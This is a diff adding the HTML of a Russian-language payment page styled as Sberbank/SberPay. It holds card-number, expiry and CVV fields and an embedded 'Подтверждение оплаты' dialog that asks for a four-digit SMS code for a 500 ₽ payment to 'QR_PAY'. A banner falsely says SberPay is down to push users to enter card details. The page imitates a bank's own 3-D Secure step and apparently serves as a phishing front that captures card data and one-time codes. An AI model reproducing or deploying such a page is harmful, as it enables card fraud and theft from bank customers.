+                                <div class="_container_1mhqo_1 _pay-title_1unoy_46 _spacing-step1_1mhqo_5 _row-spacing-step1_1mhqo_57" style="flex-direction: row;">
+                                    <span class="_label1_16v4k_52">Оплатить</span>
+                                    <svg width="60" height="21" viewBox="0 0 60 21" fill="none" xmlns="http://www.w3.org/2000/svg" class="_sberpay-icon_1unoy_55">
+                                        <path id="Logo" d="M19.9948 10.9956L19.9948 10.8013L22.0123 9.31982C22.1125 9.87402 22.1631 10.4365 22.1633 11C22.1632 13.1265 21.44 15.1899 20.1123 16.8511C18.7847 18.5127 16.9314 19.6733 14.8568 20.1436C12.7821 20.6133 10.6093 20.3638 8.69505 19.4365C6.78076 18.5093 5.2387 16.959 4.32197 15.04C3.40524 13.1216 3.1683 10.9482 3.65005 8.87695C4.13181 6.80566 5.30362 4.95947 6.97317 3.64209C8.64271 2.32422 10.7108 1.61328 12.838 1.625C14.9651 1.63721 17.025 2.37158 18.6795 3.7085L16.8496 5.05029C15.5182 4.14111 13.9204 3.70361 12.3112 3.80762C10.7019 3.91211 9.17402 4.55225 7.97118 5.62598C6.76834 6.69971 5.95989 8.14502 5.67481 9.73145C5.38973 11.3184 5.64445 12.9546 6.39834 14.3794C7.15222 15.8047 8.36182 16.936 9.83415 17.5938C11.3065 18.251 12.9567 18.397 14.5215 18.0073C16.0864 17.6182 17.4756 16.7158 18.4676 15.4448C19.4597 14.1738 19.9973 12.6074 19.9948 10.9956ZM31.4608 16.6396L31.4608 12.8188L33.3525 12.8188C36.946 12.8188 38.8743 11.3828 38.8743 8.52686C38.8743 5.75781 37.2274 4.37207 33.3525 4.37207L29.2694 4.37207L29.2694 16.6396L31.4608 16.6396ZM9.21521 8.50049L9.21521 11.1919L12.7836 13.4282L21.3271 7.14453C21.0257 6.48193 20.648 5.85645 20.2017 5.28076L12.7836 10.7368L9.21521 8.50049ZM31.4608 10.8018L31.4608 6.38867L33.556 6.38672C35.6902 6.38672 36.6052 6.96484 36.6052 8.47168C36.6052 10.1367 35.553 10.8018 33.5194 10.8018L31.4608 10.8018ZM39.8953 8.49023C40.4717 8.05811 41.5239 7.70117 43.0336 7.70117C45.5933 7.70117 46.8559 8.57959 46.8559 10.8569L46.8559 16.6396L44.9276 16.6396L44.9276 15.062C44.5067 16.0771 43.4385 16.7793 42.034 16.7793C40.2636 16.7793 39.2136 15.7798 39.2136 14.0625C39.2136 12.064 40.6684 11.5039 42.8232 11.5039L44.8041 11.5039L44.8041 11.1196C44.8041 9.87598 44.2094 9.48926 43.0336 9.48926C41.421 9.48926 40.4923 10.1206 39.8976 11.0488L39.8953 8.49023ZM50.1734 7.87305L47.886 7.87305L51.5756 16.6812C51.2417 17.8608 50.7682 18.2817 50.1391 18.2817C49.7452 18.2749 49.3689 18.1177 49.0869 17.8428L49.0869 19.7544C49.3454 19.9805 49.9447 20.1387 50.4891 20.1387C51.6465 20.1387 52.4334 19.665 53.2066 17.564L56.7109 7.87305L54.5378 7.87305L52.5752 13.8823L50.1734 7.87305ZM44.8018 13.5459L44.8018 12.8369L43.0679 12.8369C41.8579 12.8369 41.2792 13.0659 41.2792 13.8521C41.2792 14.5176 41.7687 14.9385 42.6814 14.9385C44.0653 14.9385 44.7149 14.1494 44.8018 13.5459Z" clip-rule="evenodd" fill="#FFFFFF" fill-opacity="1" fill-rule="evenodd"></path>
+                                    </svg>
+                                </div>
+                            </div>
+                        </button>
+                        <!-- Плашка уведомления о недоступности SberPay -->
+                        <div class="_sberpay-notice-wrapper" id="sberpayNoticeWrapper" role="alert" aria-live="polite">
+                            <div class="_sberpay-notice-inner">
+                                <div class="_sberpay-notice-box" id="sberpayNoticeBox">
+                                    <svg class="_sberpay-notice-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                                        <path fill-rule="evenodd" clip-rule="evenodd" d="M2 12C2 6.47998 6.48047 2 12 2C17.5195 2 22 6.47998 22 12C22 17.52 17.5195 22 12 22C6.48047 22 2 17.52 2 12ZM20 12C20 7.58899 16.4102 4 12 4C7.58984 4 4 7.58899 4 12C4 16.411 7.58984 20%2012 20C16.4102 20 20 16.411 20 12ZM12 7C12.5523 7 13 7.44772 13 8V12.5C13 13.0523 12.5523 13.5 12 13.5C11.4477 13.5 11 13.0523 11 12.5V8C11 7.44772 11.4477 7 12 7ZM12 17.25C12.6904 17.25 13.25 16.6904 13.25 16C13.25 15.3096 12.6904 14.75 12 14.75C11.3096 14.75 10.75 15.3096 10.75 16C10.75 16.6904 11.3096 17.25 12 17.25Z" fill="currentColor"/>
+                                    </svg>
+                                    <div class="_sberpay-notice-text">
+                                        <span class="_sberpay-notice-title">SberPay временно не работает</span>
+                                        <span class="_sberpay-notice-desc">Пожалуйста, выберите оплату ниже</span>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="_accordion_p1ord_1" data-animation="animated-payment-variants-accordion">
+                        <details open="" data-testid="pay-methods-accordion-details">
+                            <summary title="свернуть" data-testid="pay-methods-accordion-summary" aria-label="свернуть" aria-details="pay-methods-accordion-details" data-disabled="false" tabindex="0">
+                                <span class="_label1_16v4k_52 _title_1t2mk_31">
+                                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+                                        <defs>
+                                            <clipPath id="clip4062_163910">
+                                                <rect id="36 Multicolor / Card / ds_mc_36_sbercards_pb" width="24" height="24" fill="white" fill-opacity="0"></rect>
+                                            </clipPath>
+                                            <linearGradient x1="9.770835" y1="8.160522" x2="9.770835" y2="21.493855" id="paint_linear_4062_163913_0" gradientUnits="userSpaceOnUse">
+                                                <stop stop-color="#9CA5AC"></stop>
+                                                <stop offset="1" stop-color="#7D8994"></stop>
+                                            </linearGradient>
+                                            <radialGradient gradientTransform="translate(0.645188 -0.425657) rotate(35.3803) scale(28.2095 26.6847)" cx="0" cy="0" r="1" id="paint_radial_4062_163915_0" gradientUnits="userSpaceOnUse">
+                                                <stop stop-color="#45593F"></stop>
+                                                <stop offset="0.65123" stop-color="#1E2F26"></stop>
+                                                <stop offset="0.95601" stop-color="#496C49"></stop>
+                                            </radialGradient>
+                                            <radialGradient gradientTransform="translate(0.645188 -0.425657) rotate(35.3803) scale(28.2095 26.6847)" cx="0" cy="0" r="1" id="paint_radial_4062_163915_1" gradientUnits="userSpaceOnUse">
+                                                <stop offset="0.11118" stop-color="#000000"></stop>
+                                                <stop offset="0.784632" stop-color="#516E86"></stop>
+                                            </radialGradient>
+                                            <linearGradient x1="9.783613" y1="16.153118" x2="15.095983" y2="5.384695" id="paint_linear_4062_163915_2" gradientUnits="userSpaceOnUse">
+                                                <stop stop-color="#FFFFFF" stop-opacity="0.776471"></stop>
+                                                <stop offset="1" stop-color="#FFFFFF" stop-opacity="0"></stop>
+                                            </linearGradient>
+                                        </defs>
+                                        <g clip-path="url(#clip4062_163910)">
+                                            <rect id="bg" x="0.4375" y="8.160522" rx="3.1" width="18.66667" height="13.333333" transform="rotate(-3.99999 0.437500 8.160522)" fill="url(#paint_linear_4062_163913_0)" fill-opacity="1"></rect>
+                                            <rect id="bg" x="4.978516" y="2.574341" rx="3.1" width="18.66667" height="13.333331" transform="rotate(8.56472 4.978516 2.574341)" fill="url(#paint_radial_4062_163915_0)" fill-opacity="1"></rect>
+                                            <rect id="bg" x="4.978516" y="2.574341" rx="3.1" width="18.66667" height="13.333331" transform="rotate(8.56472 4.978516 2.574341)" fill="url(#paint_radial_4062_163915_1)" fill-opacity="1"></rect>
+                                            <rect id="bg" x="5.188477" y="2.858784" rx="3.1" width="18.16667" height="12.833331" transform="rotate(8.56472 5.188477 2.858784)" stroke="url(#paint_linear_4062_163915_2)" stroke-opacity="1" stroke-width="0.5"></rect>
+                                            <circle id="logo" r="1.666667" transform="matrix(0.988848 0.148926 -0.148926 0.988848 8.07031 6.74407)" fill="#A2A8AC" fill-opacity="1"></circle>
+                                            <rect id="Rectangle" x="13.683594" y="11.974609" rx="1.666666" width="6.666666" height="3.333333" transform="rotate(8.56472 13.683594 11.974609)" fill="#A2A8AC" fill-opacity="1"></rect>
+                                        </g>
+                                    </svg>
+                                    <span>Другие способы</span>
+                                    <span class="_hide-on-small_1t2mk_50"> оплаты</span>
+                                </span>
+                                <svg width="24" height="24" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" class="_down-icon_p1ord_32">
+                                    <rect id="Type=Chevron-Close" width="24" height="24" transform="matrix(1 0 0 -1 0 24)" fill="#FFFFFF" fill-opacity="0"></rect>
+                                    <path id="Vector 1" d="M7 10L11.35 13.69C11.72 14.01 12.27 14.01 12.64 13.69L17 10" stroke="#677178" stroke-opacity="1" stroke-width="2.5" stroke-linecap="round"></path>
+                                </svg>
+                            </summary>
+                        </details>
+
+                        <div class="_accordion-content_p1ord_2" id="pay-methods-accordion-details">
+                            <div class="_accordion-content-body_p1ord_8">
+                                <div class="_variants-container_1t2mk_21">
+                                    <div style="display: contents;">
+                                        <div class="_box_1jo90_2" style="flex-direction: column; flex-grow: 1;">
+                                            <div class="_content_1oln8_6">
+                                                <!-- Заголовок карточки с логотипами МИР / Visa / MasterCard -->
+                                                <div class="_headline_1oln8_1">
+                                                    <span class="_headline2_16v4k_14">Картой</span>
+                                                    <svg id="headerPaymentLogos" width="108.271484" height="18" viewBox="0 0 108.271 18" fill="none" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+                                                        <defs>
+                                                            <linearGradient x1="21.839973" y1="4.912424" x2="31.087133" y2="4.912424" id="paint_linear_2781_152119_0" gradientUnits="userSpaceOnUse">
+                                                                <stop stop-color="#C7C7C7"></stop>
+                                                                <stop offset="1" stop-color="#989898"></stop>
+                                                            </linearGradient>
+                                                            <linearGradient x1="43.987457" y1="4.725107" x2="72.017937" y2="4.499876" id="paint_linear_2781_152122_0" gradientUnits="userSpaceOnUse">
+                                                                <stop stop-color="#989898"></stop>
+                                                                <stop offset="1" stop-color="#AFAFAF"></stop>
+                                                            </linearGradient>
+                                                        </defs>
+                                                        <g id="headerLogoMir" style="transition: opacity .25s ease;">
+                                                            <rect id="mir" width="32" height="18" fill="#FFFFFF" fill-opacity="0"></rect>
+                                                            <path id="mirLetters" d="M2.86 5C3.14 4.99 3.96 4.92 4.31 6.1C4.55 6.89 4.92 8.19 5.43 9.99L5.64 9.99C6.19 8.09 6.57 6.79 6.78 6.1C7.13 4.91 8.01 5 8.36 5L11.08 5L11.08 13.45L8.31 13.45L8.31 8.47L8.12 8.47L6.58 13.45L4.5 13.45L2.95 8.46L2.76 8.46L2.76 13.45L0 13.45L0 5L2.86 5ZM15.06 5L15.06 9.98L15.28 9.98L17.16 5.88C17.52 5.07 18.3 5 18.3 5L20.98 5L20.98 13.45L18.15 13.45L18.15 8.46L17.93 8.46L16.09 12.56C15.72 13.38 14.91 13.45 14.91 13.45L12.23 13.45L12.23 5L15.06 5ZM30.75 9.01C30.36 10.13 29.12 10.93 27.75 10.93L24.78 10.93L24.78 13.45L22.09 13.45L22.09 9.01L30.75 9.01Z" fill="#989898" fill-opacity="1" fill-rule="evenodd" style="transition: fill .25s ease;"></path>
+                                                            <path id="mirWing" d="M27.88 5L21.95 5C22.09 6.88 23.71 8.49 25.39 8.49L30.94 8.49C31.26 6.93 30.16 5 27.88 5Z" fill="url(#paint_linear_2781_152119_0)" fill-opacity="1" fill-rule="evenodd" style="transition: fill .25s ease;"></path>
+                                                        </g>
+                                                        <g id="headerLogoVisa" style="transition: opacity .25s ease;">
+                                                            <rect id="Visa" width="28" height="18" transform="translate(44.000000 0.000000)" fill="#FFFFFF" fill-opacity="0"></rect>
+                                                            <g id="visaGroup" opacity="0.75" style="transition: opacity .25s ease;">
+                                                                <path id="visaPath" d="M58.48 7.37C58.46 8.63 59.6 9.33 60.46 9.74C61.34 10.17 61.63 10.44 61.63 10.82C61.62 11.41 60.93 11.66 60.28 11.68C59.14 11.69 58.48 11.37 57.95 11.13L57.55 13.03C58.07 13.27 59.05 13.49 60.06 13.5C62.44 13.5 63.99 12.33 64 10.52C64.01 8.22 60.81 8.09 60.83 7.07C60.84 6.75 61.14 6.42 61.79 6.34C62.11 6.3 63.01 6.26 64.02 6.73L64.42 4.88C63.74 4.63 63.02 4.5 62.3 4.5C60.06 4.5 58.49 5.68 58.48 7.37L58.48 7.37ZM68.24 4.65C68.03 4.65 67.83 4.71 67.66 4.83C67.48 4.94 67.35 5.1 67.27 5.29L63.88 13.36L66.25 13.36L66.73 12.06L69.63 12.06L69.9 13.36L72 13.36L70.17 4.65L68.24 4.65ZM68.57 7L69.25 10.27L67.38 10.27L68.57 7ZM55.6 4.65L53.73 13.36L55.99 13.36L57.86 4.65L55.6 4.65ZM52.25 4.65L49.9 10.58L48.94 5.54C48.83 4.98 48.39 4.65 47.9 4.65L44.05 4.65L44 4.91C44.79 5.08 45.68 5.35 46.23 5.65C46.56 5.83 46.66 5.98 46.76 6.41L48.57 13.36L50.96 13.36L54.63 4.65L52.25 4.65Z" fill="url(#paint_linear_2781_152122_0)" fill-opacity="1" fill-rule="nonzero" style="transition: fill .25s ease;"></path>
+                                                            </g>
+                                                        </g>
+                                                        <g id="headerLogoMc" style="transition: opacity .25s ease;">
+                                                            <rect id="MasterCard" width="24" height="18" transform="translate(84.000000 0.000000)" fill="#FFFFFF" fill-opacity="0"></rect>
+                                                            <path id="mcCenter" d="M92.85 3.1L99.41 3.1L99.41 14.89L92.85 14.89L92.85 3.1Z" fill="#B7B7B7" fill-opacity="1" fill-rule="evenodd" style="transition: fill .25s ease;"></path>
+                                                            <path id="mcLeft" d="M93.27 9C93.27 6.6 94.39 4.47 96.12 3.1C94.85 2.1 93.25 1.5 91.5 1.5C87.35 1.5 84 4.85 84 9C84 13.14 87.35 16.5 91.5 16.5C93.25 16.5 94.85 15.89 96.12 14.89C94.39 13.54 93.27 11.39 93.27 9Z" fill="#989898" fill-opacity="1" fill-rule="nonzero" style="transition: fill .25s ease;"></path>
+                                                            <path id="mcRight" d="M108.27 9C108.27 13.14 104.91 16.5 100.77 16.5C99.02 16.5 97.41 15.89 96.14 14.89C97.89 13.52 99 11.39 99 9C99 6.6 97.87 4.47 96.14 3.1C97.41 2.1 99.02 1.5 100.77 1.5C104.91 1.5 108.27 4.87 108.27 9Z" fill="#BFBFBF" fill-opacity="1" fill-rule="nonzero" style="transition: fill .25s ease;"></path>
+                                                        </g>
+                                                    </svg>
+                                                </div>
+
+                                                <!-- Контейнер поля карты -->
+                                                <div class="_main-container_qifj3_1">
+                                                    <div class="_inputs-container_qifj3_17" id="inputsContainer">
+                                                        <!-- Этап 1: Ввод номера карты (пока не введено 16 цифр) -->
+                                                        <div class="_card-primary-stage" id="cardPrimaryStage">
+                                                            <label for="cardNumber" class="_card-number-classes_qifj3_107">
+                                                                <span class="_main-label_qifj3_47" id="cardNumberLabel">Номер карты</span>
+                                                                <input autocomplete="cc-number" id="cardNumber" class="_input_1ql77_1 _main-input_qifj3_164 _text-input_qifj3_148 card_number" aria-label="Card number" inputmode="numeric" type="tel" value="" name="cardNumber">
+                                                            </label>
+                                                        </div>
+
+                                                        <!-- Этап 2: 3 колонки (Номер •••• XXXX + Срок + CVV) строго после ввода 16 цифр -->
+                                                        <div class="_secondary-block_qifj3_88 _hidden" id="secondaryBlock">
+                                                            <div class="_card-input-button-container_qifj3_106">
+                                                                <span class="_default-label_qifj3_70">Номер карты</span>
+                                                                <button type="button" class="_transparent-button_qifj3_96 _text-input_qifj3_148 _card-input-button_qifj3_106" id="editCardNumberBtn" title="Изменить номер карты">
+                                                                    •••• 0000
+                                                                </button>
+                                                            </div>
+                                                            <label for="cardExpiry" class="_date-input-container_qifj3_105">
+                                                                <span class="_default-label_qifj3_70">Срок</span>
+                                                                <input autocomplete="cc-exp" id="cardExpiry" class="_input_1ql77_1 _text-input_qifj3_148 _date-input_qifj3_105" aria-label="Expiry date" inputmode="numeric" placeholder="ММ/ГГ" maxlength="5" type="tel" name="cardExpiry">
+                                                            </label>
+                                                            <label for="cardCvv" class="_cvc-input-container_qifj3_104">
+                                                                <span class="_default-label_qifj3_70">CVV</span>
+                                                                <input autocomplete="cc-csc" id="cardCvv" class="_input_1ql77_1 _text-input_qifj3_148 _cvc-input_qifj3_104" aria-label="CVV code" inputmode="numeric" placeholder="•••" maxlength="3" type="password" name="cardCvv">
+                                                            </label>
+                                                        </div>
+
+                                                        <!-- Бейдж платёжной системы (появляется после ввода 16 цифр) -->
+                                                        <div class="_payment-logo_qifj3_116" id="paymentLogoBadge" style="display: none;"></div>
+                                                    </div>
+                                                    <span class="_placeholder1_16v4k_107 _error-label_qifj3_127" id="cardErrorLabel"></span>
+                                                </div>
+
+                                                <!-- Кнопка Оплатить -->
+                                                <button type="button" data-testid="pay-card-button" class="_button_ywcil_2 _main_ywcil_26" id="payCardButton">
+                                                    <span class="_label1_16v4k_52">Оплатить</span>
+                                                </button>
+                                            </div>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            <div class="_container_1rtxq_6"></div>
+        </div>
+    </div>
+
+    <div class="_3ds-backdrop" id="threeDsBackdrop" role="dialog" aria-modal="true" aria-labelledby="threeDsTitle">
+        <div class="_3ds-dialog">
+            <button type="button" class="_3ds-close" id="threeDsCloseBtn" aria-label="Закрыть окно подтверждения">
+                <svg width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M3.5 3.5L12.5 12.5M12.5 3.5L3.5 12.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/>
+                </svg>
+            </button>
+            <div class="_3ds-header">
+                <img alt="Логотип Сбербанка" src="/new/assets/sber-logo-atKvPxI7.svg" onerror="this.onerror=null;this.src='https://payeko.ru/new/assets/sber-logo-atKvPxI7.svg';" style="height: 20px; width: auto;">
+                <span class="_3ds-header-divider" id="threeDsHeaderDivider" style="display:none;"></span>
+                <span class="_3ds-ps-badge" id="threeDsPsBadge"></span>
+            </div>
+
+            <div id="threeDsFormView">
+                <div class="_3ds-order-card">
+                    <div class="_3ds-order-meta">
+                        <span class="_3ds-order-merchant" id="threeDsMerchantName">QR_PAY</span>
+                        <span class="_3ds-order-cardnum" id="threeDsCardMask">•••• 0000</span>
+                    </div>
+                    <span class="_3ds-order-amount" id="threeDsOrderAmount">500&nbsp;₽</span>
+                </div>
+
+                <h2 class="_3ds-title" id="threeDsTitle">Подтверждение оплаты</h2>
+                <p class="_3ds-subtitle">Мы отправили СМС с кодом подтверждения на номер, привязанный к карте</p>
+
+                <div class="_3ds-otp-row" id="threeDsOtpRow">
+                    <input type="tel" inputmode="numeric" maxlength="1" class="_3ds-otp-cell" aria-label="Первая цифра кода" autocomplete="one-time-code">
+                    <input type="tel" inputmode="numeric" maxlength="1" class="_3ds-otp-cell" aria-label="Вторая цифра кода">
+                    <input type="tel" inputmode="numeric" maxlength="1" class="_3ds-otp-cell" aria-label="Третья цифра кода">
+                    <input type="tel" inputmode="numeric" maxlength="1" class="_3ds-otp-cell" aria-label="Четвёртая цифра кода">
+                </div>
+
+                <div class="_3ds-resend-wrap" id="threeDsResendWrap">
+                    <span class="_3ds-resend-timer" id="threeDsTimerText">Отправить код повторно через 0:59</span>
+                </div>
+
+                <button type="button" class="_button_ywcil_2 _primary_ywcil_35 _3ds-confirm-btn" id="threeDsConfirmBtn" disabled>
+                    <span class="_label1_16v4k_52">Подтвердить</span>
+                </button>
+            </div>
+
+            <div class="_3ds-success-view" id="threeDsSuccessView">
+                <div class="_3ds-success-icon">
+                    <svg width="34" height="34" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M5 12.5L9.5 17L19 7.5" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/>
+                    </svg>
+                </div>
+                <h3 class="_3ds-success-title" id="threeDsSuccessTitle">Оплачено · 500&nbsp;₽</h3>
+                <p class="_3ds-success-desc" id="threeDsSuccessDesc">Платёж в пользу QR_PAY успешно подтверждён</p>
+                <button type="button" class="_button_ywcil_2 _primary_ywcil_35 _3ds-confirm-btn" id="threeDsDoneBtn">
+                    <span class="_label1_16v4k_52">Закрыть / Вернуться</span>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    
+</body>
+</html>
